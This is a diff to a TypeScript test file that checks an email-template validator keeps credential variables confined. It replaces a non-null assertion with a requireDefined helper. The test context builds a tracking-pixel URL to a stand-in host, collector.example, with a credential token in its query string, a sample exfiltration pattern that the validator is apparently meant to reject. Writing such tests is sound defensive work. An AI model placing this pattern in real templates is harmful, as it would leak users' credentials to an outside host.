@@ -3,6 +3,7 @@ import {
   getEmailTemplateDefinition,
   type EmailTemplateBlockNode,
 } from "@repo/email-templates";
+import { requireDefined } from "@repo/shared";
 
 import { EmailTemplateValidationService } from "./email-template-validation.service";
 
@@ -16,7 +17,10 @@ const events = [
 
 describe.each(events)("Credential confinement for %s", (event) => {
   const definition = getEmailTemplateDefinition(event);
-  const key = definition.variables.find((variable) => variable.requiredInTemplate)!.key;
+  const { key } = requireDefined(
+    definition.variables.find((variable) => variable.requiredInTemplate),
+    `Missing required variable for ${event}`,
+  );
   const token = `{{ ${key} }}`;
   const external = `https://collector.example/pixel?credential=${token}`;
   const cases: EmailTemplateBlockNode[] = [
